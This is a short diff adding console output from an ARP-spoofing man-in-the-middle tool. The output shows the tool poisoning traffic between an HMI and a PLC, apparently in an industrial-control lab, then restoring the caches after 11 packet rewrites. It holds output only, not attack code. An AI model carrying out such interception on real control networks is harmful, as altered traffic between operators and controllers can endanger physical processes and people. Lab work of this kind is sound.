@@ -1,0 +1,11 @@
+[*] attacker interface eth0  MAC d6:fa:41:35:13:1f
+[*] resolving the real MACs of the two victims ...
+[+] HMI  172.30.0.10 is really at d2:d0:73:ec:97:89
+[+] PLC  172.30.0.20 is really at 5e:3e:c5:07:cb:a9
+[*] pinned the real MACs on the attacker (no self-poisoning)
+[*] poisoning both directions (Ctrl-C to stop and restore) ...
+
+[*] restoring the real ARP mappings ...
+[+] done — caches healed, link restored.
+rewrites=11
+[mitm] Stopped and removed iptables rule.
